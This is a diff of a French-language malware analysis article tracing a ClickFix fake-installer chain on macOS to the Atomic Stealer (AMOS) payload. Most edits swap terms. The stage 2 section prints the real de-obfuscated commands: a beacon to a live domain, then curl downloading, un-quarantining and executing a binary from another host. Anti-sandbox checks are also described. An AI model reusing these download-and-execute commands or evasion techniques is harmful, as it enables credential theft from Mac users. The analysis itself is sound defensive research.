@@ -11,11 +11,13 @@ permalink: /fr/articles/analyzing-amos-stealer-campaign/
 
 # Introduction
 
-Cet article suit une chaîne d'infection macOS complète, d'une seule ligne de shell collée dans un terminal jusqu'à la charge compilée qui l'attend au bout. Il y a quatre étages, chacun avec sa propre saveur d'obfuscation, et j'ai essayé d'expliquer non seulement ce que chacun fait mais pourquoi il a été construit ainsi. Le dernier étage est là où ça devient vraiment intéressant : un Mach-O signé ad-hoc qui cache chaque chaîne qu'il utilise, embarque sa propre stack cryptographique, et lie sa clé de déchiffrement à l'intégrité de son propre code.
+Cet article suit une chaîne d'infection macOS complète, d'une seule ligne de shell collée dans un terminal jusqu'à le payload compilé qui l'attend au bout. Il y a quatre stages, chacun avec sa propre saveur d'obfuscation, et j'ai essayé d'expliquer non seulement ce que chacun fait mais pourquoi il a été construit ainsi. Le dernier stage est là où ça devient vraiment intéressant : un Mach-O signé ad-hoc qui cache chaque chaîne qu'il utilise, embarque sa propre stack cryptographique, et lie sa clé de déchiffrement à l'intégrité de son propre code.
 
 # Contexte
 
 Les faux installeurs sont actuellement l'un des moyens préférés pour distribuer du malware. Il suffit de regarder le guide d'installation de [*Claude Code*](https://code.claude.com/docs/en/quickstart) pour voir à quel point il est facile de pousser du malware depuis un domaine qui imite un nom légitime. Si tu veux creuser ce pattern précis, je recommande la lecture de cet [article](https://www.trendmicro.com/fr_fr/research/26/e/installfix-and-claude-code.html).
+
+![0 days without somebody getting pwned by fake installers](/assets/img/analyzing-amos-stealer-campaign/cover.png)
 
 L'exemple présenté ici est légèrement différent. Quelqu'un que je connais cherchait une version crackée de l'un des outils de la suite Adobe Creative Cloud (c'est une mauvaise idée, s'il te plaît ne fais pas ça). On m'a dit que la méthode d'installation était vraiment simple : une seule commande à coller dans le terminal. Par chance la personne ne l'a jamais exécutée, donc j'ai récupéré une copie propre du point d'entrée. J'ai décidé de reverser la chaîne d'infection pour montrer concrètement ce que ce simple collage lui aurait coûté.
 
@@ -25,15 +27,15 @@ Ce pattern de livraison a un nom : **ClickFix**. Le site dit au visiteur de copi
 
 # Sommaire
 
-- [Étage 0 - Exécution de la commande du faux installeur](#étage-0---exécution-de-la-commande-du-faux-installeur)
-- [Étage 1 - Loader zsh obfusqué](#étage-1---loader-zsh-obfusqué)
-- [Étage 2 - Beacon et récupération de la charge](#étage-2---beacon-et-récupération-de-la-charge)
-- [Étage 3 - La charge Mach-O](#étage-3---la-charge-mach-o)
-- [Identifier la charge - Atomic Stealer (AMOS)](#identifier-la-charge---atomic-stealer-amos)
+- [Stage 0 - Exécution de la commande du faux installeur](#stage-0---exécution-de-la-commande-du-faux-installeur)
+- [Stage 1 - Loader zsh obfusqué](#stage-1---loader-zsh-obfusqué)
+- [Stage 2 - Beacon et récupération du payload](#stage-2---beacon-et-récupération-du-payload)
+- [Stage 3 - Le payload Mach-O](#stage-3---le-payload-mach-o)
+- [Identifier le payload - Atomic Stealer (AMOS)](#identifier-le-payload---atomic-stealer-amos)
 - [Conclusion](#conclusion)
 - [Indicateurs de compromission](#indicateurs-de-compromission)
 
-# Étage 0 - Exécution de la commande du faux installeur
+# Stage 0 - Exécution de la commande du faux installeur
 
 Le point d'entrée collé dans le Terminal par la victime :
 
@@ -53,11 +55,11 @@ Trois choses dans ce one-liner sont délibérées :
 - **`openssl base64 -d -A` plutôt que `base64 -d`.** Le flag `-A` permet à `openssl` d'avaler tout le blob sur une seule ligne, ce qu'`openssl` refuse autrement. Ça garde aussi la commande à l'écart du pattern `base64 -d` plus couramment surveillé, bien que les deux soient trivialement détectables si tu cherches l'un ou l'autre.
 - **`curl | zsh`.** Le script est pipé directement dans le shell, donc il n'atterrit jamais sur le disque et l'antivirus on-access n'a aucun fichier à scanner. Le flag `-s` supprime la barre de progression, donc le terminal reste silencieux et la victime ne voit rien qui ressemble à un téléchargement.
 
-Le chemin `/curl/<64-hex>` ressemble à un jeton par victime plutôt qu'à un nom de fichier statique. Je n'ai pas pu le confirmer sans un second échantillon, mais sa forme, plus les en-têtes de tracking qu'on verra à l'étage 2, vont dans ce sens.
+Le chemin `/curl/<64-hex>` ressemble à un token par victime plutôt qu'à un nom de fichier statique. Je n'ai pas pu le confirmer sans un second échantillon, mais sa forme, plus les en-têtes de tracking qu'on verra au stage 2, vont dans ce sens.
 
 ---
 
-# Étage 1 - Loader zsh obfusqué
+# Stage 1 - Loader zsh obfusqué
 
 Le serveur renvoie un script zsh. Environ 95% de celui-ci ne fait absolument rien :
 
@@ -112,11 +114,11 @@ PAYLOAD_END
 eval "${zt070w}"
 ```
 
-Le préfixe `H4sI` est l'apparence du magic gzip `1f 8b 08` une fois encodé en base64, ce qui est un moyen rapide de repérer une charge compressée dans un script sans rien décoder. Extraire ce blob et inverser les deux couches donne l'étage 2.
+Le préfixe `H4sI` est l'apparence du magic gzip `1f 8b 08` une fois encodé en base64, ce qui est un moyen rapide de repérer un payload compressé dans un script sans rien décoder. Extraire ce blob et inverser les deux couches donne le stage 2.
 
 ---
 
-# Étage 2 - Beacon et récupération de la charge
+# Stage 2 - Beacon et récupération du payload
 
 Le script décompressé utilise une approche d'obfuscation différente. Chaque chaîne, y compris les noms de commandes, est construite à l'exécution à partir d'échappements octaux `printf`, donc greper le fichier à la recherche d'une URL, d'un domaine ou même de `curl` ne renvoie rien :
 
@@ -149,7 +151,7 @@ xattr
 chmod
 ```
 
-En les resubstituant on obtient la version lisible de l'étage 2 :
+En les resubstituant on obtient la version lisible du stage 2 :
 
 ```bash
 id -u                      # assigné à une variable, jamais utilisé ensuite
@@ -161,7 +163,7 @@ curl -fsS -4 --connect-timeout 5 --max-time 10 -X POST \
   -H 'BuildID: AgIqxBZb-TnKd_Jro0epBynuU0_UawhKjCy0w41XWyII' \
   "https://haven-vibe.com/api/metrics/run?event=pasted" &
 
-# 2. Téléchargement et exécution de l'étage 3
+# 2. Téléchargement et exécution du stage 3
 curl -o /tmp/helper "https://haven-10.com/2kqYRM0DCrnyJgoS4gVLl_FHJRRdTUhGCbjyuYwpZ6c/kis/update" \
   && xattr -c /tmp/helper \
   && chmod +x /tmp/helper \
@@ -170,17 +172,17 @@ curl -o /tmp/helper "https://haven-10.com/2kqYRM0DCrnyJgoS4gVLl_FHJRRdTUhGCbjyuY
 
 Ce qu'il fait réellement, dans l'ordre :
 
-1. **Deux valeurs d'hôte sont collectées, puis ignorées.** `id -u` donne l'UID courant et `sysctl -n hw.memsize` donne la quantité de RAM. Ce sont les deux briques classiques d'un contrôle de privilège et d'un contrôle de VM/sandbox, donc c'est tentant d'étiqueter cette section « recon ». Mais dans cet échantillon les résultats sont stockés dans `oodu32aksy` et `dmtxfwknd9` et jamais relus : rien ne branche dessus et aucune valeur n'est envoyée au serveur. Fonctionnellement elles appartiennent au code mort de l'étage 1, et le fait que le même idiome de padding apparaisse dans les deux étages suggère un générateur partagé. Deux lectures sont possibles : soit l'opérateur a gardé les appels de recon mais retiré la logique qui s'en servait, soit ce sont de purs leurres destinés à faire chasser à l'analyste une routine de fingerprinting qui n'existe pas.
-2. **Beacon.** Un POST vers `haven-vibe.com` sans corps, backgroundé avec `&` et complètement muselé (`</dev/null >/dev/null 2>&1`). Le paramètre `event=pasted` est de la télémétrie opérateur confirmant que le collage ClickFix a bien eu lieu, tandis que les en-têtes `user` et `BuildID` ressemblent à des jetons de tracking par victime et par campagne/affilié. `-fsS` le garde discret mais échoue proprement sur une erreur HTTP, `-4` force IPv4 pour éviter une résolution dual-stack lente, et le serrage `--connect-timeout 5 --max-time 10` garantit qu'un hôte de télémétrie injoignable ne peut pas bloquer l'infection. À noter : le domaine du beacon n'est pas le domaine de la charge, donc télémétrie et livraison reposent sur des infrastructures séparées et peuvent être démantelées indépendamment.
-3. **Téléchargement.** L'étage 3 est écrit dans `/tmp/helper`.
-4. **`xattr -c` sur le fichier déposé.** C'est généralement décrit comme un contournement de Gatekeeper, et c'est l'intention, mais le détail compte ici : `curl` ne pose pas `com.apple.quarantine`. Cet attribut est appliqué par les applications qui l'activent via `LSFileQuarantineEnabled`, c'est-à-dire les navigateurs et clients mail, pas les téléchargeurs en ligne de commande. Donc cet appel efface presque certainement un attribut qui n'a jamais été posé. C'est du boilerplate défensif, réutilisé depuis une chaîne où le fichier arrivait bien via une application qui met en quarantaine. À noter aussi que `-c` retire *tous* les attributs étendus, pas seulement celui de quarantaine.
+1. **Deux valeurs d'hôte sont collectées, puis ignorées.** `id -u` donne l'UID courant et `sysctl -n hw.memsize` donne la quantité de RAM. Ce sont les deux briques classiques d'un contrôle de privilège et d'un contrôle de VM/sandbox, donc c'est tentant d'étiqueter cette section « recon ». Mais dans cet échantillon les résultats sont stockés dans `oodu32aksy` et `dmtxfwknd9` et jamais relus : rien ne branche dessus et aucune valeur n'est envoyée au serveur. Fonctionnellement elles appartiennent au code mort du stage 1, et le fait que le même idiome de padding apparaisse dans les deux stages suggère un générateur partagé. Deux lectures sont possibles : soit l'opérateur a gardé les appels de recon mais retiré la logique qui s'en servait, soit ce sont de purs leurres destinés à faire chasser à l'analyste une routine de fingerprinting qui n'existe pas.
+2. **Beacon.** Un POST vers `haven-vibe.com` sans corps, backgroundé avec `&` et complètement muselé (`</dev/null >/dev/null 2>&1`). Le paramètre `event=pasted` est de la télémétrie opérateur confirmant que le collage ClickFix a bien eu lieu, tandis que les en-têtes `user` et `BuildID` ressemblent à des tokens de tracking par victime et par campagne/affilié. `-fsS` le garde discret mais échoue proprement sur une erreur HTTP, `-4` force IPv4 pour éviter une résolution dual-stack lente, et le serrage `--connect-timeout 5 --max-time 10` garantit qu'un hôte de télémétrie injoignable ne peut pas bloquer l'infection. À noter : le domaine du beacon n'est pas le domaine du payload, donc télémétrie et livraison reposent sur des infrastructures séparées et peuvent être démantelées indépendamment.
+3. **Téléchargement.** Le stage 3 est écrit dans `/tmp/helper`.
+4. **`xattr -c` sur le fichier déposé.** C'est généralement décrit comme un bypass de Gatekeeper, et c'est l'intention, mais le détail compte ici : `curl` ne pose pas `com.apple.quarantine`. Cet attribut est appliqué par les applications qui l'activent via `LSFileQuarantineEnabled`, c'est-à-dire les navigateurs et clients mail, pas les téléchargeurs en ligne de commande. Donc cet appel efface presque certainement un attribut qui n'a jamais été posé. C'est du boilerplate défensif, réutilisé depuis une chaîne où le fichier arrivait bien via une application qui met en quarantaine. À noter aussi que `-c` retire *tous* les attributs étendus, pas seulement celui de quarantaine.
 5. **Exécution.** Chaque étape est chaînée avec `&&`, donc le binaire ne tourne que si le téléchargement, l'appel `xattr` et le `chmod` ont tous réussi.
 
-Puisque `xattr -c` est un no-op ici, il ne nous dit rien sur ce qu'est réellement l'étage 3. `chmod +x` suivi d'une exécution directe est cohérent avec un exécutable compilé, mais un script avec un shebang serait lancé exactement de la même manière. Le seul moyen de trancher était de récupérer le fichier, ce qui fait l'objet de la section suivante.
+Puisque `xattr -c` est un no-op ici, il ne nous dit rien sur ce qu'est réellement le stage 3. `chmod +x` suivi d'une exécution directe est cohérent avec un exécutable compilé, mais un script avec un shebang serait lancé exactement de la même manière. Le seul moyen de trancher était de récupérer le fichier, ce qui fait l'objet de la section suivante.
 
 ---
 
-# Étage 3 - La charge Mach-O
+# Stage 3 - Le payload Mach-O
 
 J'ai récupéré le fichier depuis l'hôte de distribution et l'ai analysé sans jamais l'exécuter. Tout ce qui suit vient des en-têtes Mach-O, du désassemblage, et du rejeu de l'arithmétique propre au binaire dans un émulateur CPU, ce qui suffit à reconstruire les chaînes qu'il cache sans laisser une seule instruction tourner sur un vrai processus macOS.
 
@@ -197,11 +199,11 @@ Carte d'identité :
 | Construit avec         | SDK 26.2.0, macOS minimum 11.0 (arm64) et 10.15 (x86_64)                     |
 | Symboles               | Strippés                                                                      |
 
-Deux choses sautent aux yeux immédiatement. L'identifiant de signature commence par `setup-`, ce qui colle joliment à l'histoire du faux installeur, et le fichier n'est que signé ad-hoc. Ça veut dire qu'aucun certificat Apple Developer n'a jamais été impliqué, donc sur un téléchargement normalement mis en quarantaine Gatekeeper refuserait de l'exécuter d'emblée. Ça ne marche ici que parce que le fichier arrive via `curl`, qui n'applique jamais l'attribut de quarantaine en premier lieu. Le `xattr -c` de l'étage 2 protège un scénario dont l'opérateur n'a plus besoin.
+Deux choses sautent aux yeux immédiatement. L'identifiant de signature commence par `setup-`, ce qui colle joliment à l'histoire du faux installeur, et le fichier n'est que signé ad-hoc. Ça veut dire qu'aucun certificat Apple Developer n'a jamais été impliqué, donc sur un téléchargement normalement mis en quarantaine Gatekeeper refuserait de l'exécuter d'emblée. Ça ne marche ici que parce que le fichier arrive via `curl`, qui n'applique jamais l'attribut de quarantaine en premier lieu. Le `xattr -c` du stage 2 protège un scénario dont l'opérateur n'a plus besoin.
 
 ## Un binaire qui ne contient quasiment aucune chaîne
 
-La table d'imports a treize entrées une fois qu'on écarte `dyld_stub_binder`, que le linker ajoute à chaque binaire. C'est remarquablement peu pour une charge fonctionnelle :
+La table d'imports a treize entrées une fois qu'on écarte `dyld_stub_binder`, que le linker ajoute à chaque binaire. C'est remarquablement peu pour un payload fonctionnel :
 
 ```
 __chkstk_darwin   __stack_chk_fail   __stack_chk_guard   _dyld_get_image_header
@@ -210,7 +212,7 @@ getsectiondata    malloc             memcpy              pthread_main_np
 strstr
 ```
 
-Il n'y a pas de réseau, pas d'API fichier, pas d'API processus. Tout ce dont la charge a réellement besoin est résolu à l'exécution via `dlsym`, donc rien d'incriminant n'apparaît dans la table d'imports pour qu'un scanner statique le signale.
+Il n'y a pas de réseau, pas d'API fichier, pas d'API processus. Tout ce dont le payload a réellement besoin est résolu à l'exécution via `dlsym`, donc rien d'incriminant n'apparaît dans la table d'imports pour qu'un scanner statique le signale.
 
 La situation des chaînes est encore plus extrême. Toute la section `__TEXT.__cstring` fait **14 octets de long**, et elle contient exactement deux chaînes : `__TEXT` et `__text`. C'est tout le contenu littéral du binaire. Chaque autre chaîne, y compris chaque nom d'API passé à `dlsym`, est assemblée sur la pile octet par octet via des chaînes d'opérations de multiplication, addition et xor, puis effacée avec une boucle de zéros dès que l'appel retourne. Un dump mémoire pris quelques instructions plus tard ne trouverait rien.
 
@@ -238,11 +240,11 @@ Ces constantes alimentent une stack cryptographique complète que l'auteur a éc
 
 La fonction HMAC est appelée 3 116 fois en une seule exécution. Quatre de ces appels sont de la dérivation de clé, et l'un d'eux utilise une clé toute à zéro, ce qui est la convention HKDF-Extract. Les autres **3 112 sont chaînés** : le premier hashe le sel suivi d'un compteur big-endian de 1, et chaque appel ensuite hashe la sortie du précédent. C'est la boucle interne de PBKDF2-HMAC-SHA256, avec un compte d'itérations de 3 112.
 
-Mis bout à bout, la charge embarque son propre AEAD : PBKDF2 pour étirer la clé, un keystream en mode compteur basé sur HMAC pour la confidentialité, et un tag HMAC pour l'intégrité. Pas d'AES, pas de ChaCha, rien d'emprunté au système. Tout est bâti sur le cœur SHA-256 dont ils ont pris la peine de cacher les constantes.
+Mis bout à bout, le payload embarque son propre AEAD : PBKDF2 pour étirer la clé, un keystream en mode compteur basé sur HMAC pour la confidentialité, et un tag HMAC pour l'intégrité. Pas d'AES, pas de ChaCha, rien d'emprunté au système. Tout est bâti sur le cœur SHA-256 dont ils ont pris la peine de cacher les constantes.
 
 ## La suite anti-analyse
 
-Récupérer les chaînes de la pile donne la liste complète de ce que la charge vérifie avant de faire quoi que ce soit. Elle est longue, et clairement maintenue par quelqu'un qui suit l'outillage.
+Récupérer les chaînes de la pile donne la liste complète de ce que le payload vérifie avant de faire quoi que ce soit. Elle est longue, et clairement maintenue par quelqu'un qui suit l'outillage.
 
 Variables d'environnement, lues via `getenv` :
 
@@ -289,13 +291,13 @@ zf4dtjrdmf     z31fhxyq0j     c07t508tg1j2     c02tm2zbhx87
 16419285-2711-56f7-a9ed-f41e752e1009
 ```
 
-Ce ne sont pas des patterns génériques, ce sont des machines individuelles. Quelqu'un a soumis cette famille de malware à une sandbox ou à un service d'analyse, l'opérateur l'a remarqué, a collecté les identifiants matériels des machines qui l'ont fait, et les a codés en dur dans le build pour que ces hôtes précis ne revoient jamais la charge. Si tu fais tourner une sandbox et qu'une de ces valeurs correspond à la tienne, tu es grillé et ça vaut le coup de les faire tourner.
+Ce ne sont pas des patterns génériques, ce sont des machines individuelles. Quelqu'un a soumis cette famille de malware à une sandbox ou à un service d'analyse, l'opérateur l'a remarqué, a collecté les identifiants matériels des machines qui l'ont fait, et les a codés en dur dans le build pour que ces hôtes précis ne revoient jamais le payload. Si tu fais tourner une sandbox et qu'une de ces valeurs correspond à la tienne, tu es grillé et ça vaut le coup de les faire tourner.
 
 ## La détection n'arrête pas le malware, elle casse la clé
 
 C'est la partie que j'ai trouvée vraiment maligne, et c'est la raison pour laquelle patcher les contrôles ne marche pas.
 
-Dans la plupart des malwares, un contrôle anti-analyse se termine par un branchement : si un debugger est trouvé, sortir. Tu peux déjouer ça en inversant le saut. Ici, rien de tel. Chaque contrôle qui se déclenche fait plutôt un ou-exclusif d'une constante distincte dans un unique mot de flags tenu sur la pile. L'exécution continue normalement dans les deux cas, et il n'y a aucune différence visible dans le flot de contrôle.
+Dans la plupart des malwares, un contrôle anti-analyse se termine par un branchement : si un debugger est trouvé, sortir. Tu peux déjouer ça en inversant le saut. Ici, rien de tel. Chaque contrôle qui se déclenche XOR plutôt une constante distincte dans un unique mot de flags tenu sur la pile. L'exécution continue normalement dans les deux cas, et il n'y a aucune différence visible dans le flot de contrôle.
 
 Ce mot de flags est ensuite replié dans la clé de déchiffrement tout à la fin. La clé fait 36 octets et est construite en deux moitiés :
 
@@ -306,7 +308,7 @@ clé = [ 4 octets dérivés des flags de détection ]
 
 Deux conséquences découlent de cette construction.
 
-D'abord, le binaire hashe son propre code exécutable et utilise le digest comme matériel de clé. Change un seul octet de la section de code, que ce soit en patchant un contrôle anti-debug ou en laissant un debugger écrire un breakpoint logiciel dans une copie sauvegardée, et la clé change avec. La charge déchiffre alors en charabia.
+D'abord, le binaire hashe son propre code exécutable et utilise le digest comme matériel de clé. Change un seul octet de la section de code, que ce soit en patchant un contrôle anti-debug ou en laissant un debugger écrire un breakpoint logiciel dans une copie sauvegardée, et la clé change avec. Le payload déchiffre alors en charabia.
 
 Ensuite, si un quelconque contrôle d'environnement se déclenche, le mot de flags n'est plus zéro et la clé est de nouveau fausse. Pas de message d'erreur, pas de sortie anticipée, rien sur quoi poser un breakpoint. Le malware produit simplement du bruit et ne fait rien, et l'analyste se retrouve à fixer un programme qui semble marcher mais ne révèle jamais rien. Obtenir le vrai plaintext exige un environnement réellement propre plutôt qu'un environnement qu'on a fait paraître propre.
 
@@ -317,16 +319,16 @@ sha256(__TEXT.__text)   = ccf64bd8006497c59ed49c7da3a581d1d7a8ad880d684dcdd59b59
 constante stockée        = ccf64bd8006497c59ed49c7da3a581d1d7a8ad880d684dcdd59b5944e33be031
 ```
 
-Le binaire embarque son propre hash de code attendu. Le ou-exclusif du hash calculé contre celui stocké donne donc 32 octets nuls sur un échantillon intact, et quelque chose d'imprévisible sur un échantillon patché. C'est une façon très propre de bâtir le contrôle d'intégrité dans la clé plutôt que dans une comparaison qu'on pourrait sauter, et c'est agréable de pouvoir prouver le design plutôt que de l'inférer du désassemblage.
+Le binaire embarque son propre hash de code attendu. Le XOR du hash calculé contre celui stocké donne donc 32 octets nuls sur un échantillon intact, et quelque chose d'imprévisible sur un échantillon patché. C'est une façon très propre de bâtir le contrôle d'intégrité dans la clé plutôt que dans une comparaison qu'on pourrait sauter, et c'est agréable de pouvoir prouver le design plutôt que de l'inférer du désassemblage.
 
-Il y a un effet de bord que l'auteur n'a peut-être pas voulu. Puisque le self-hash ne contribue rien du tout quand il passe, et qu'aucune valeur spécifique à l'hôte n'entre jamais dans la dérivation, la clé est identique sur chaque machine propre. Elle n'est pas par victime, contrairement aux jetons des étages précédents.
+Il y a un effet de bord que l'auteur n'a peut-être pas voulu. Puisque le self-hash ne contribue rien du tout quand il passe, et qu'aucune valeur spécifique à l'hôte n'entre jamais dans la dérivation, la clé est identique sur chaque machine propre. Elle n'est pas par victime, contrairement aux tokens des stages précédents.
 
 ## Ce qu'il fait sur une machine propre
 
 Quand tous les contrôles passent, la séquence est courte et très délibérée :
 
-1. Il alloue un buffer avec `mmap`, puis appelle **`mlock`** dessus. Ça épingle les pages en mémoire physique pour que la charge déchiffrée ne puisse jamais être écrite en swap, ce qui veut dire qu'elle ne peut pas être récupérée plus tard depuis le fichier de swap. C'est de l'anti-forensics appliqué au disque qu'il ne touche jamais.
-2. Il déchiffre la charge dans ce buffer verrouillé.
+1. Il alloue un buffer avec `mmap`, puis appelle **`mlock`** dessus. Ça épingle les pages en mémoire physique pour que le payload déchiffré ne puisse jamais être écrite en swap, ce qui veut dire qu'elle ne peut pas être récupérée plus tard depuis le fichier de swap. C'est de l'anti-forensics appliqué au disque qu'il ne touche jamais.
+2. Il déchiffre le payload dans ce buffer verrouillé.
 3. Il appelle `dlopen` sur `/System/Library/Frameworks/Carbon.framework/Carbon`.
 4. Il appelle `TransformProcessType` avec `kProcessTransformToUIElementApplication`, ce qui retire le processus du Dock et du sélecteur d'applications.
 5. Il résout `OpenDefaultComponent`, `AECreateDesc`, `OSALoad`, `OSAExecute`, `OSADispose` et `CloseComponent`, ouvre le composant `'osa '` / `'scpt'` par défaut, et exécute un AppleScript compilé **à l'intérieur de son propre processus**.
@@ -346,7 +348,7 @@ FasdUAS 1.101.10 ... .aevtoappnull ... .aevtoappnull ... ascr ... FADEDEAD
 
 Il n'y a pas un seul littéral de chaîne dedans. Pas de `do shell script`, pas d'URL, pas de chemin de fichier, pas de `tell application`. Structurellement c'est un gestionnaire `on run` vide, ce qui veut dire qu'écrit tel quel il ne fait absolument rien.
 
-Je vois deux lectures honnêtes. Soit c'est une sonde de capacité, où le loader vérifie que l'exécution d'AppleScript en process fonctionne et que le processus a les permissions nécessaires avant de s'engager dans quoi que ce soit de bruyant, soit l'échantillon que j'ai récupéré est un build par étapes où le vrai script est livré séparément. Ce qui ressort de la section chiffrée plus bas fait pencher légèrement vers la seconde, mais pas assez pour que je tranche.
+Je vois deux lectures honnêtes. Soit c'est une sonde de capacité, où le loader vérifie que l'exécution d'AppleScript en process fonctionne et que le processus a les permissions nécessaires avant de s'engager dans quoi que ce soit de bruyant, soit l'échantillon que j'ai récupéré est un build multi-stage où le vrai script est livré séparément. Ce qui ressort de la section chiffrée plus bas fait pencher légèrement vers la seconde, mais pas assez pour que je tranche.
 
 ## Récupérer la clé, et ce qu'elle ouvre
 
@@ -384,9 +386,9 @@ Donc la conclusion est plus forte que « le reste est verrouillé derrière des 
 
 Ça recadre ce qu'est cet échantillon. Toute sa durée de vie process est : lancer les contrôles, déchiffrer un blob de 194 octets, exécuter un AppleScript vide dans son propre processus, retourner de `main`, sortir. Rien d'autre n'arrive.
 
-Deux lectures encore, et cette fois je penche vers la première. Soit le matériel de clé restant arrive du C2, ce qui voudrait dire qu'un binaire capturé est délibérément sans valeur à lui seul et que l'opérateur peut révoquer chaque échantillon simplement en coupant le serveur, soit les 79 Ko sont du poids-leurre transporté pour faire paraître la charge substantielle. Vu le soin dépensé sur tout le reste de ce binaire, un design délibéré semble bien plus probable que 79 Ko de padding.
+Deux lectures encore, et cette fois je penche vers la première. Soit le matériel de clé restant arrive du C2, ce qui voudrait dire qu'un binaire capturé est délibérément sans valeur à lui seul et que l'opérateur peut révoquer chaque échantillon simplement en coupant le serveur, soit les 79 Ko sont du poids mort leurre (decoy) embarqué pour faire paraître le payload substantiel. Vu le soin dépensé sur tout le reste de ce binaire, un design délibéré semble bien plus probable que 79 Ko de padding.
 
-Dans un cas comme dans l'autre, le point pratique à retenir pour quiconque regarde cette famille, c'est que le fichier seul ne livrera pas sa charge, aussi propre que soit ton environnement d'analyse. Il faudrait capturer l'échange de clé, ce qui veut dire attraper l'échantillon en live sur une machine qui passe tous les contrôles, avec une capture réseau complète qui tourne.
+Dans un cas comme dans l'autre, le point pratique à retenir pour quiconque regarde cette famille, c'est que le fichier seul ne livrera pas son payload, aussi propre que soit ton environnement d'analyse. Il faudrait capturer l'échange de clé, ce qui veut dire attraper l'échantillon en live sur une machine qui passe tous les contrôles, avec une capture réseau complète qui tourne.
 
 ## Ce qu'en font les scanners
 
@@ -402,19 +404,19 @@ Les deux rapports listent aussi des adresses IP contactées. Je ne les publie pa
 
 ---
 
-# Identifier la charge - Atomic Stealer (AMOS)
+# Identifier le payload - Atomic Stealer (AMOS)
 
 Tout ce qui précède cette ligne a été écrit avant que j'aie une réponse à la question sur laquelle l'article se termine. Depuis, j'ai repassé la littérature publique sur les infostealers macOS, et je suis assez confiant pour mettre un nom sur la famille : il s'agit d'**Atomic macOS Stealer**, mieux connu sous le nom d'**AMOS**.
 
-Je veux être précis sur le genre de confiance que c'est. Rien de ce qui suit ne vient de l'échantillon lui-même. Je n'ai pas eu de second build non chiffré, et je n'ai pas capturé d'échange C2 live. Ce qui suit est une correspondance au niveau de la famille : chaque choix de design distinctif récupéré à l'étage 3 a un pendant AMOS documenté, et pris ensemble ils sont trop spécifiques pour être une coïncidence. C'est de l'attribution par empreinte, pas par déchiffrement.
+Je veux être précis sur le genre de confiance que c'est. Rien de ce qui suit ne vient de l'échantillon lui-même. Je n'ai pas eu de second build non chiffré, et je n'ai pas capturé d'échange C2 live. Ce qui suit est une correspondance au niveau de la famille : chaque choix de design distinctif récupéré au stage 3 a un pendant AMOS documenté, et pris ensemble ils sont trop spécifiques pour être une coïncidence. C'est de l'attribution par empreinte, pas par déchiffrement.
 
 AMOS est vendu en malware-as-a-service depuis avril 2023, distribué via Telegram et des forums de hackers autour de 3 000 $ par mois ([SentinelOne](https://www.sentinelone.com/blog/atomic-stealer-threat-actor-spawns-second-variant-of-macos-malware-sold-on-telegram/)), et en 2025 il était devenu la plus grande famille de malware macOS en volume : la télémétrie de Sophos le place à environ 40% de toutes les mises à jour de protection macOS cette année-là, et près de la moitié de tous les signalements clients liés aux stealers depuis ([Sophos](https://www.sophos.com/en-us/blog/why-amos-matters-the-macos-malware-stealing-data-at-scale)). Chaque détail opérationnel que cet article a récupéré de façon indépendante s'aligne avec le fonctionnement documenté d'AMOS :
 
 - **L'appât.** Un faux installeur cracké plus un collage Terminal ClickFix n'est pas un pattern générique ici, c'est la méthode de livraison signature d'AMOS. Trend Micro a documenté une campagne AMOS dédiée bâtie autour exactement de ce prétexte, des applis macOS crackées utilisées comme hameçon ([Trend Micro](https://www.trendmicro.com/en_us/research/25/i/an-mdr-analysis-of-the-amos-stealer-campaign.html)).
-- **L'empreinte anti-VM.** Les contrôles `hw.model`, `machdep.cpu.brand_string` et registre IOKit récupérés de la table de constantes de l'étage 3, cherchant `qemu`, `vmware` et `kvm`, sont les mêmes champs et les mêmes cibles documentés pour l'évasion de sandbox d'AMOS ([Sophos](https://www.sophos.com/en-us/blog/why-amos-matters-the-macos-malware-stealing-data-at-scale)).
+- **L'empreinte anti-VM.** Les contrôles `hw.model`, `machdep.cpu.brand_string` et registre IOKit récupérés de la table de constantes du stage 3, cherchant `qemu`, `vmware` et `kvm`, sont les mêmes champs et les mêmes cibles documentés pour l'évasion de sandbox d'AMOS ([Sophos](https://www.sophos.com/en-us/blog/why-amos-matters-the-macos-malware-stealing-data-at-scale)).
 - **Le cœur AppleScript.** La logique de vol d'AMOS est bâtie autour d'AppleScript plutôt que d'une routine Mach-O native, y compris une astuce bien connue où il usurpe l'invite de mot de passe macOS avec un appel `display dialog` et un champ réponse masqué, puis remet le mot de passe capturé au processus du stealer ([Picus Security](https://www.picussecurity.com/resource/blog/atomic-stealer-amos-macos-threat-analysis)). C'est une réponse plausible, et franchement plus intéressante, à ce que l'AppleScript de 194 octets encore vide dans cet échantillon était censé devenir.
-- **La charge verrouillée par le C2.** Sophos décrit des clients AMOS s'enregistrant auprès du C2 via un endpoint de style `/api/join/` et ne tirant qu'ensuite d'autres tâches. C'est précisément la forme de la lacune que cet article n'a pas pu combler : un bloc de 79 Ko, indépendamment keyé, que le binaire ne peut pas déchiffrer seul. Si la clé de ce bloc n'existe que sur le serveur de l'opérateur et n'est remise qu'après le check-in, ça expliquerait pourquoi balayer le fichier à la recherche de structure n'a rien donné.
-- **Le tracking de build par affilié.** Les en-têtes `user` et `BuildID` de l'étage 2 se lisent naturellement comme de la comptabilité MaaS une fois qu'on connaît le modèle : AMOS n'est pas l'outil privé d'un seul opérateur, c'est un produit vendu à de nombreux affiliés, et chacun reçoit un build distinct pour suivre son propre trafic.
+- **Le payload verrouillé par le C2.** Sophos décrit des clients AMOS s'enregistrant auprès du C2 via un endpoint de style `/api/join/` et ne tirant qu'ensuite d'autres tâches. C'est précisément la forme de la lacune que cet article n'a pas pu combler : un bloc de 79 Ko, indépendamment keyé, que le binaire ne peut pas déchiffrer seul. Si la clé de ce bloc n'existe que sur le serveur de l'opérateur et n'est remise qu'après le check-in, ça expliquerait pourquoi balayer le fichier à la recherche de structure n'a rien donné.
+- **Le tracking de build par affilié.** Les en-têtes `user` et `BuildID` du stage 2 se lisent naturellement comme de la comptabilité MaaS une fois qu'on connaît le modèle : AMOS n'est pas l'outil privé d'un seul opérateur, c'est un produit vendu à de nombreux affiliés, et chacun reçoit un build distinct pour suivre son propre trafic.
 
 Si le reste de la chaîne colle à ce point, alors ce que les 79 Ko contiennent le plus probablement, une fois déverrouillés avec une clé que cet échantillon ne porte jamais, c'est la vraie routine de collecte d'AMOS : items du Keychain, mots de passe de navigateur enregistrés, cookies et données d'autofill, extensions de portefeuilles de cryptomonnaies, et fichiers tirés du Bureau, des Documents et des Notes. Je n'ai pas vérifié que ce build précis fait exactement ça. Je suis assez confiant dans la correspondance de famille pour le dire, et assez honnête pour signaler que le fichier devant moi refuse toujours de le prouver.
 
